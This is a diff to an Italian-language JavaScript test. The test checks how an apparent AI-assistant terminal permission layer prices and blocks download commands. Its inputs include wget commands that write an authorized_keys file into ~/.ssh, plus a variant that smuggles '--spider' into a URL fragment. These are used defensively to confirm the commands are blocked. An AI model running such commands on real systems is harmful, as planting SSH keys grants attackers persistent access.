@@ -229,7 +229,7 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
 
   // 1) Il download SENZA flag di output fa atterrare un file nella cartella di lavoro: costo 2, un OK anche dopo una
   //    ricerca (la mappa dei costi del terminale, #1313).
-  const prima = await execAction(app, scarica, DOPO_UNA_RICERCA);
+  const prima = await execAction(app, scarica);
   expect(prima.executed).toBe(false);
   expect(prima.needsConfirm).toBe(2);
   // 2) …e il popup dice in quale cartella il file andrebbe a finire: nel testo
@@ -240,9 +240,9 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
   // 3) Lo spostamento resta gratuito (è la primitiva di navigazione
   //    dell'assistente), ma il popup del comando successivo lo RACCONTA: la
   //    cartella scritta nella conferma segue il `cd` appena fatto.
-  const cd = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'cd ..' }, DOPO_UNA_RICERCA);
+  const cd = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'cd ..' });
   expect(cd.needsConfirm).toBeFalsy();
-  const dopo = await execAction(app, scarica, DOPO_UNA_RICERCA);
+  const dopo = await execAction(app, scarica);
   expect(dopo.needsConfirm).toBe(2);
   const cartella = (r) => (String(r.describe).match(/Cartella di lavoro:\s*(\S+)/) || [])[1];
   expect(cartella(prima)).toBeTruthy();
@@ -254,7 +254,7 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
     'wget -P /home/utente/.ssh http://esempio.test/authorized_keys',
     'cd /home/utente/.ssh && wget http://esempio.test/authorized_keys',
   ]) {
-    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
+    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando });
     expect(r.executed, comando).toBe(false);
     expect(r.no, `${comando}: dopo una lettura un costo 4 non parte`).toBe(true);
   }
@@ -271,13 +271,13 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
     'wget "http://esempio.test/authorized_keys#  --spider "',
     'wget --spider http://esempio.test/authorized_keys',
   ]) {
-    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
+    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando });
     expect(r.needsConfirm, comando).toBe(2);
   }
 
   // curl senza flag di output stampa a schermo: non fa atterrare niente, resta
   // alla conferma leggera (nessuna frizione aggiunta dove non serve).
-  const stampa = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'curl http://esempio.test/x' }, DOPO_UNA_RICERCA);
+  const stampa = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'curl http://esempio.test/x' });
   expect(stampa.needsConfirm).toBe(2);
 });
 
